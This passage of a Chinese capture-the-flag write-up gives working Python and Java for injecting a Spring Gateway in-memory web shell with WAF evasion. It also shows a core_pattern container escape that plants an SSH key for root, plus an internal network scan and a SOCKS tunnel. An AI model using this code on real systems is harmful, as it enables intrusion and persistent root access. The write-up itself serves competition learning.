String[]&#123;&quot;/bin/sh&quot;,&quot;-c&quot;,cmd + &quot; 2&gt;&amp;1&quot;&#125;).getInputStream()).useDelimiter(&quot;\\A&quot;).next();<br>        return new ResponseEntity(execResult, HttpStatus.OK);<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>可以看到在run方法里，obj传进来的就是上面那个requestMappingHandlerMapping</p>
+<p>registerHandlerMethod是RequestMappingHandlerMapping里专门用来注册handler的方法</p>
+<p>不过是私有的，所以要先getDeclaredMethod再setAccessible(true)</p>
+<p>最后invoke一下，把ec方法和&#x2F;cmd5.ico这个路径绑在一起</p>
+<p>整个包在try里，注册失败就返回error，不会影响别的路由</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795699603063-76967993-0cba-46a7-82d5-eb080ad24601.png" srcset="/img/loading.gif" lazyload></p>
+<p>而ec方法是真正干活的</p>
+<p>它会接收POST过来的body直接当成命令，交给&#x2F;bin&#x2F;sh -c去跑，输出读出来原样返回</p>
+<p>这里面的Runtime.getRuntime().exec是在字节码里跑的，WAF看的是请求体，所以管不着它</p>
+<p>注意这边的类要用JDK 8编译，因为容器里跑的是JDK 8，高版本编译出来的字节码它加载不了</p>
+<p><font style="color:rgb(51, 51, 51);">编译的时候还要带上Spring的那几个jar，因为类里引用了ResponseEntity、RequestMappingInfo这些</font></p>
+<p>注入只要一次，还是走建路由、refresh那条路，refresh完类就定义进去了</p>
+<p>回显ok就说明注册成果了，之后我们可以顺手把这个路由DELETE掉，不用再refresh</p>
+<p>之后我们可以直接对这个&#x2F;cmd5.ico去发POST请求包了，类似下边这样子</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs plain">POST /cmd5.ico HTTP/1.1<br>Host: 8.130.159.121:8080<br>Content-Type: text/plain<br><br>printf %s aWQ7IHVuYW1lIC1y | base64 -d | sh 2&gt;&amp;1; echo &quot;[exit=$?]&quot;<br></code></pre></td></tr></table></figure>
+
+<p>不过第一次注入的命令可能有点长，我们也可以直接用脚本完成注入和内存马后续发包RCE的过程</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br><span class="line">105</span><br><span class="line">106</span><br><span class="line">107</span><br><span class="line">108</span><br><span class="line">109</span><br><span class="line">110</span><br><span class="line">111</span><br><span class="line">112</span><br><span class="line">113</span><br><span class="line">114</span><br><span class="line">115</span><br><span class="line">116</span><br><span class="line">117</span><br><span class="line">118</span><br><span class="line">119</span><br><span class="line">120</span><br><span class="line">121</span><br><span class="line">122</span><br><span class="line">123</span><br><span class="line">124</span><br><span class="line">125</span><br><span class="line">126</span><br><span class="line">127</span><br><span class="line">128</span><br><span class="line">129</span><br><span class="line">130</span><br><span class="line">131</span><br><span class="line">132</span><br><span class="line">133</span><br><span class="line">134</span><br><span class="line">135</span><br><span class="line">136</span><br><span class="line">137</span><br><span class="line">138</span><br><span class="line">139</span><br><span class="line">140</span><br><span class="line">141</span><br><span class="line">142</span><br><span class="line">143</span><br><span class="line">144</span><br><span class="line">145</span><br><span class="line">146</span><br><span class="line">147</span><br><span class="line">148</span><br><span class="line">149</span><br><span class="line">150</span><br><span class="line">151</span><br><span class="line">152</span><br><span class="line">153</span><br><span class="line">154</span><br><span class="line">155</span><br><span class="line">156</span><br><span class="line">157</span><br><span class="line">158</span><br><span class="line">159</span><br><span class="line">160</span><br><span class="line">161</span><br><span class="line">162</span><br><span class="line">163</span><br><span class="line">164</span><br><span class="line">165</span><br><span class="line">166</span><br><span class="line">167</span><br><span class="line">168</span><br><span class="line">169</span><br><span class="line">170</span><br><span class="line">171</span><br><span class="line">172</span><br><span class="line">173</span><br><span class="line">174</span><br></pre></td><td class="code"><pre><code class="hljs plain">import base64<br>import json<br>import os<br>import re<br>import sys<br>import time<br>import requests<br>import urllib3<br><br>urllib3.disable_warnings()<br>MEM_ROUTE = &quot;cmdmem4&quot;<br>RESULT_RE = re.compile(r&quot;Result = &#x27;(.*?)&#x27;\], order = &quot;, re.S)<br>HERE = os.path.dirname(os.path.abspath(__file__))<br><br><br>def b64(s):<br>    return base64.b64encode(s if isinstance(s, bytes) else s.encode()).decode()<br><br><br>def body_of(spel):<br>    return &#123;&quot;filters&quot;: [&#123;&quot;name&quot;: &quot;AddResponseHeader&quot;,<br>                         &quot;args&quot;: &#123;&quot;name&quot;: &quot;Result&quot;, &quot;value&quot;: spel&#125;&#125;],<br>            &quot;uri&quot;: &quot;http://127.0.0.1:8080&quot;&#125;<br><br><br>def unescape(raw):<br>    try:<br>        return json.loads(&#x27;&quot;&#x27; + raw + &#x27;&quot;&#x27;)<br>    except ValueError:<br>        return raw.replace(&quot;\\n&quot;, &quot;\n&quot;).replace(&#x27;\\&quot;&#x27;, &#x27;&quot;&#x27;).replace(&quot;\\\\&quot;, &quot;\\&quot;)<br><br><br># ---------------------------------------------------------------- 注入 SpEL<br>def mem_body(class_file, path):<br>    code = b64(open(class_file, &quot;rb&quot;).read())<br>    cls = &quot;T(Class).forName(&#x27;org.springframework.cglib.co&#x27;+&#x27;re.ReflectUtils&#x27;)&quot;<br>    bytes_ = &quot;T(org.springframework.util.Base64Utils).decodeFromString(&#x27;&quot; + code + &quot;&#x27;)&quot;<br>    loader = &quot;T(Thread).currentThread().getContextClassLoader()&quot;<br>    spel = (&quot;#&#123;&quot; + cls<br>            + &quot;.getMethod(&#x27;defineClass&#x27;,new Class[]&#123;T(String),T(byte[]),T(ClassLoader)&#125;)&quot;<br>            + &quot;.invoke(null,new Object[]&#123;&#x27;CmdGoldenToken4&#x27;,&quot; + bytes_ + &quot;,&quot; + loader + &quot;&#125;)&quot;<br>            + &quot;.getMethod(&#x27;run&#x27;,new Class[]&#123;T(Object),T(String)&#125;)&quot;<br>            + &quot;.invoke(T(Class).forName(&#x27;CmdGoldenToken4&#x27;).newInstance(),&quot;<br>            + &quot;new Object[]&#123;@requestMappingHandlerMapping,&#x27;&quot; + path + &quot;&#x27;&#125;)&#125;&quot;)<br>    return body_of(spel)<br><br>class WafBlocked(Exception):<br>    pass<br><br><br>class Client:<br>    def __init__(self, base):<br>        self.base = base.rstrip(&quot;/&quot;)<br>        self.s = requests.Session()<br>        self.s.trust_env = False<br><br>    def _send(self, method, path, **kw):<br>        try:<br>            return self.s.request(method, self.base + path,<br>                                  timeout=kw.pop(&quot;timeout&quot;, 30), **kw)<br>        except (requests.exceptions.ConnectionError,<br>                requests.exceptions.ReadTimeout) as e:<br>            raise WafBlocked(f&quot;&#123;method&#125; &#123;path&#125;: 连接被重置/超时 → 命中 WAF&quot;) from e<br><br>    def put_route(self, rid, body):<br>        return self._send(&quot;POST&quot;, f&quot;/actuator/gateway/routes/&#123;rid&#125;&quot;, json=body).status_code<br><br>    def refresh(self):<br>        return self._send(&quot;POST&quot;, &quot;/actuator/gateway/refresh&quot;, timeout=90).status_code<br><br>    def read_result(self, rid, tries=4):<br>        for _ in range(tries):<br>            r = self._send(&quot;GET&quot;, f&quot;/actuator/gateway/routes/&#123;rid&#125;&quot;, timeout=25)<br>            if r.status_code == 200:<br>                m = RESULT_RE.search(r.text)<br>                return unescape(m.group(1)) if m else r.text<br>            time.sleep(8)<br>        return None<br><br>    def delete_route(self, rid):<br>        return self._send(&quot;DELETE&quot;, f&quot;/actuator/gateway/routes/&#123;rid&#125;&quot;).status_code<br><br>    # ------------------------------------------------------------ 内存马执行<br>    def ms_run(self, cmd, path=&quot;/cmd5.ico&quot;, timeout=60):<br>        &quot;&quot;&quot;POST 到内存马执行一条命令, 返回 (退出码, 输出)。<br><br>        - 命令整体 base64: 请求体里只剩 base64 字符, 躲 POST 体规则<br>        - 末尾补 [exit=N]: 命令零输出时避免 Scanner.next() 抛异常 → 500<br>        &quot;&quot;&quot;<br>        wrapped = (&#x27;printf %s &#x27; + b64(cmd)<br>                   + &#x27; | base64 -d | sh 2&gt;&amp;1; echo &quot;[exit=$?]&quot;&#x27;)<br>        r = self._send(&quot;POST&quot;, path, data=wrapped.encode(), timeout=timeout)<br>        if r.status_code != 200:<br>            raise RuntimeError(f&quot;内存马返回 HTTP &#123;r.status_code&#125;: &#123;r.text[:200]&#125;&quot;)<br>        m = re.search(r&quot;\[exit=(\d+)\]\s*$&quot;, r.text)<br>        return (int(m.group(1)) if m else -1), (r.text[:m.start()] if m else r.text)<br><br><br># ---------------------------------------------------------------- 注入流程<br>def inject(c, class_file, path):<br>    print(f&quot;[*] class = &#123;class_file&#125;&quot;)<br>    print(f&quot;[*] path  = &#123;path&#125;&quot;)<br>    print(&quot;POST /routes/%s -&gt; %s&quot; % (MEM_ROUTE, c.put_route(MEM_ROUTE, mem_body(class_file, path))))<br>    print(&quot;refresh -&gt;&quot;, c.refresh())<br>    print(&quot;回显:&quot;, c.read_result(MEM_ROUTE))<br>    print(&quot;DELETE -&gt;&quot;, c.delete_route(MEM_ROUTE))<br>    # 删完不必再 refresh: 定义已从仓库移除, 以后 refresh 不会再求值它<br><br><br># ---------------------------------------------------------------- 交互 shell<br>def shell(c, path):<br>    # 先用一条无害命令探活<br>    try:<br>        rc, out = c.ms_run(&quot;echo alive&quot;, path)<br>    except (WafBlocked, RuntimeError) as e:<br>        print(f&quot;[!] 内存马不可达: &#123;e&#125;&quot;)<br>        print(&quot;[!] 先 inject, 或检查路径是否正确&quot;)<br>        sys.exit(2)<br>    if &quot;alive&quot; not in out:<br>        print(f&quot;[!] 探测回显异常: rc=&#123;rc&#125; out=&#123;out!r&#125;&quot;)<br>        sys.exit(2)<br><br>    print(f&quot;[*] 内存马 &#123;path&#125; 已就绪  输入命令回车执行, exit 退出&quot;)<br>    while True:<br>        try:<br>            line = input(&quot;memsh&gt; &quot;).strip()<br>        except (EOFError, KeyboardInterrupt):<br>            break<br>        if not line:<br>            continue<br>        if line in (&quot;exit&quot;, &quot;quit&quot;):<br>            break<br>        try:<br>            rc, out = c.ms_run(line, path)<br>            sys.stdout.write(out)<br>            if out and not out.endswith(&quot;\n&quot;):<br>                sys.stdout.write(&quot;\n&quot;)<br>            if rc != 0:<br>                print(f&quot;[exit=&#123;rc&#125;]&quot;, file=sys.stderr)<br>        except WafBlocked as e:<br>            print(&quot;[!] &quot; + str(e), file=sys.stderr)<br>        except RuntimeError as e:<br>            print(&quot;[!] &quot; + str(e), file=sys.stderr)<br><br><br>def main():<br>    a = sys.argv[1:]<br>    if len(a) &lt; 2:<br>        print(__doc__)<br>        sys.exit(1)<br><br>    c, op = Client(a[0]), a[1]<br><br>    try:<br>        if op == &quot;inject&quot;:<br>            cls = a[2] if len(a) &gt; 2 else os.path.join(HERE, &quot;CmdGoldenToken4.class&quot;)<br>            path = a[3] if len(a) &gt; 3 else &quot;/cmd5.ico&quot;<br>            if not os.path.isfile(cls):<br>                print(f&quot;[!] class 文件不存在: &#123;cls&#125;&quot;)<br>                sys.exit(1)<br>            inject(c, cls, path)<br><br>        elif op == &quot;shell&quot;:<br>            shell(c, a[2] if len(a) &gt; 2 else &quot;/cmd5.ico&quot;)<br><br>        else:<br>            print(__doc__)<br><br>    except WafBlocked as e:<br>        print(&quot;[!] &quot; + str(e))<br>        sys.exit(3)<br><br>if __name__ == &quot;__main__&quot;:<br>    main()<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795750311887-ca43db85-ec09-4e96-a798-787fdaa33f4b.png" srcset="/img/loading.gif" lazyload></p>
+<p>于是我们有了持久化利用的shell，我们来看看</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795750353180-823bd204-81b0-4e22-8267-20aaafb54fa8.png" srcset="/img/loading.gif" lazyload></p>
+<p>可以发现我们是root权限</p>
+<p>而且ls -la &#x2F;发现了根目录竟然有.dockerenv</p>
+<p>所以很明显，我们在docker容器里，也没有flag，明显flag在容器外，所以不可避免的需要容器逃逸了</p>
+<p>所以第六步，容器逃逸</p>
+<h3 id="6，容器逃逸"><a href="#6，容器逃逸" class="headerlink" title="6，容器逃逸"></a>6，容器逃逸</h3><!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795750378720-53106935-12a3-413b-82ab-b214d02319b4.png" srcset="/img/loading.gif" lazyload></p>
+<p>在根目录我们可以发现多了一个正常文件系统不会有的&#x2F;host路径</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795750450537-9fb0614e-cc1e-4f88-bb42-96f500caca4a.png" srcset="/img/loading.gif" lazyload></p>
+<p>一路深入可以发现只有proc&#x2F;sys，可能是宿主机的一部分proc被挂进来了</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795750925154-6d700fd2-9ac5-405a-8557-4b0fa71ab47d.png" srcset="/img/loading.gif" lazyload></p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795750580241-8dacf1b4-5f57-4877-a9c3-e71a4fd501c0.png" srcset="/img/loading.gif" lazyload></p>
+<p>因为容器内部是Debian机子，而这个core_pattern是core交给Ubuntu的apport崩溃收集器，所以这明显不是容器内的，更像是外部挂载进来的</p>
+<p>所以我们可以怀疑这是出题人专门留着给我们容器逃逸的后门</p>
+<p>我们知道，core_pattern是内核的一个参数，决定进程崩溃的时候core dump怎么处理</p>
+<p>而自Linux内核2.6.19之后，core_pattern还可以是Linux管道符加一个脚本或程序</p>
+<p>它的值如果以|开头，意思就是不存成文件，而是把core交给后面那个程序去处理，而这个程序是由内核在宿主机的mount namespace里以root身份启动的</p>
+<p>所以这就是我们宿主机和容器的一个接触面</p>
+<p>只要能把core_pattern改成|&#x2F;bin&#x2F;sh加某个脚本的路径，再弄崩一个进程，那个脚本就在宿主机上跑起来了，我们就可以借此逃逸了</p>
+<p>注意这里Linux自带两个限制</p>
+<p>一是core_pattern整串不能超过128个字节，二是内核是按空白切参数的，不认引号，所以里面塞不下一整条带空格的命令，只能放一个脚本路径</p>
+<p>至于脚本本身得写在容器的overlay的可写层里，毕竟如果写在tmpfs，东西在内存里，宿主机都看不见，当然也提不上运行了</p>
+<p>那么之后我们宿主机上通过upperdir加容器内路径就能找到脚本使其运行</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">cat /proc/mounts<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795758769649-406d5d4a-e377-454c-8fbd-584f15ef819d.png" srcset="/img/loading.gif" lazyload></p>
+<p>可以看到我们的挂载表写的是overlay在根目录，只有部分子路径有自己的mount才被顶掉不走overlay，可以看到还是比较少</p>
+<p>我们就在&#x2F;tmp写脚本就好了，都可以其实，写一个k.sh，我们就直接往里边写我们本机的公钥然后之后ssh连接就好了</p>
+<p>毕竟一开始就探查到了ssh服务开启</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs plain">#!/bin/sh<br>mkdir -p /root/.ssh<br>printf &#x27;%s\n&#x27; &#x27;ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIPRfsAFVTUf36iKvLuO27UGJGb1i8l4FRxncRw255x/f gw2025&#x27; &gt;&gt; /root/.ssh/authorized_keys<br>chmod 700 /root/.ssh; chmod 600 /root/.ssh/authorized_keys<br></code></pre></td></tr></table></figure>
+
+<p>之后就是还要写一下那个core_pattern，路径就是upperdir那一串</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">|/bin/sh /var/lib/docker/overlay2/0158e7b92583381e25557d75696c90d5984f79e2abcf336a060e3b1f4c21982a/diff/tmp/k.sh<br></code></pre></td></tr></table></figure>
+
+<p>这边写入如果觉得不方便也可以base64传进去再解码倒是</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795761646815-3970bca4-bdd6-49ce-bfb2-a24299a2e280.png" srcset="/img/loading.gif" lazyload></p>
+<p>写入之后触发一下core dump</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">ulimit -c unlimited; sh -c &#x27;kill -SEGV \$\$&#x27;<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795761625331-583fd2b1-dbc0-484f-9e77-ce0681d05a64.png" srcset="/img/loading.gif" lazyload></p>
+<p>至此我们已经成功将我们的公钥写入</p>
+<p>只需要测试能否ssh即可知悉是否成功写入</p>
+<h3 id="7，读取flag1"><a href="#7，读取flag1" class="headerlink" title="7，读取flag1"></a>7，读取flag1</h3><p>直接ssh连接即可</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795761869669-f3a5a746-b664-4832-b26f-aed743dcdcfc.png" srcset="/img/loading.gif" lazyload></p>
+<p>至于得到了第一个flag</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795761916744-a190c78c-0916-4427-a4e4-91ac64aaa92c.png" srcset="/img/loading.gif" lazyload></p>
+<p>我们继续看下一个flag</p>
+<h2 id="flag2"><a href="#flag2" class="headerlink" title="flag2"></a>flag2</h2><h3 id="1，内网横向嗅探"><a href="#1，内网横向嗅探" class="headerlink" title="1，内网横向嗅探"></a>1，内网横向嗅探</h3><p>先看看这台机子在内网的一个ip情况</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">ifconfig<br></code></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795762246223-da0c6fb4-e432-4b36-a172-f59a90aa1e0e.png" srcset="/img/loading.gif" lazyload></p>
+<p>发现本机在内网的ip是172.16.22.12，我们传个fscan进去看看</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">./fscan -h 172.16.22.0/24 -nobr<br></code></pre></td></tr></table></figure>
+
+<p>得到如下内容：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br></pre></td><td class="code"><pre><code class="hljs plain">root@platform:/tmp# ./fscan -h 172.16.22.0/24 -nobr<br><br>   ___                              _    <br>  / _ \     ___  ___ _ __ __ _  ___| | __ <br> / /_\/____/ __|/ __| &#x27;__/ _` |/ __| |/ /<br>/ /_\\_____\__ \ (__| | | (_| | (__|   &lt;    <br>\____/     |___/\___|_|  \__,_|\___|_|\_\   <br>                     fscan version: 1.8.4<br>start infoscan<br>(icmp) Target 172.16.22.12    is alive<br>(icmp) Target 172.16.22.14    is alive<br>(icmp) Target 172.16.22.41    is alive<br>(icmp) Target 172.16.22.88    is alive<br>(icmp) Target 172.16.22.253   is alive<br>[*] Icmp alive hosts len is: 5<br>172.16.22.88:8080 open<br>172.16.22.41:445 open<br>172.16.22.41:139 open<br>172.16.22.41:135 open<br>172.16.22.88:80 open<br>172.16.22.14:80 open<br>172.16.22.88:22 open<br>172.16.22.12:80 open<br>172.16.22.14:22 open<br>172.16.22.12:22 open<br>172.16.22.12:8080 open<br>172.16.22.41:88 open<br>[*] alive ports len is: 12<br>start vulscan<br>[*] NetInfo <br>[*]172.16.22.41<br>   [-&gt;]DC<br>   [-&gt;]172.16.22.41<br>[*] WebTitle http://172.16.22.12       code:200 len:10032  title:政务服务平台 - 门户与办事大厅<br>[*] NetBios 172.16.22.41    [+] DC:ZWFW\DC                 <br>[*] WebTitle http://172.16.22.14       code:200 len:10671  title:Apache2 Ubuntu Default Page: It works<br>[*] WebTitle http://172.16.22.88       code:200 len:4531   title:政务内网资源下载<br>[*] WebTitle http://172.16.22.88:8080  code:404 len:306    title:None<br>已完成 12/12<br>[*] 扫描结束,耗时: 11.123357706s<br></code></pre></td></tr></table></figure>
+
+<p>可以看到资产还是蛮多的</p>
+<p>活着的一共五台，172.16.22.12是宿主机自己的内网地址，172.16.22.253一个端口都没开，剩下三台各有东西</p>
+<p>172.16.22.88开着80和8080，80上是一个内网资源下载站</p>
+<p>172.16.22.14开着80和22，80是Apache的默认页</p>
+<p>172.16.22.41开着445和88，88是Kerberos，fscan直接认出来是个域控，域名叫ZWFW</p>
+<h3 id="2，搭代理隧道"><a href="#2，搭代理隧道" class="headerlink" title="2，搭代理隧道"></a>2，搭代理隧道</h3><p>因为我们后边看到要经常从本地去访问这些机器，所以我们开一个隧道</p>
+<p>一般都是Stowaways或者frp穿透，不过我们都有ssh了，直接ssh动态转发就好了</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">ssh -i gw_ed25519 -N -D 127.0.0.1:1080 -o ServerAliveInterval=10 -o ServerAliveCountMax=3 root@8.130.159.121<br></code></pre></td></tr></table></figure>
+
+<p>-N是不执行远程命令，只做转发</p>
+<p>-D 127.0.0.1:1080是在本地1080端口开一个SOCKS5代理，请求经过ssh到宿主机，再从宿主机进内网</p>
+<p>之后加个socks5h:&#x2F;&#x2F;127.0.0.1:1080就能直接访问内网的地址，socks5h的h是域名解析也交给代理那一头去做</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763682054-db2e63b0-37fa-4578-b31d-721d2260c3b4.png" srcset="/img/loading.gif" lazyload></p>
+<p>之后我们三台机子，怀疑是剩下的三个flag，那就先看172.16.22.88这台机子</p>
+<p>直接访问<a href="http://172.16.22.88:80看看">http://172.16.22.88:80看看</a></p>
+<!-- 这是一张图片，ocr 内容为： -->
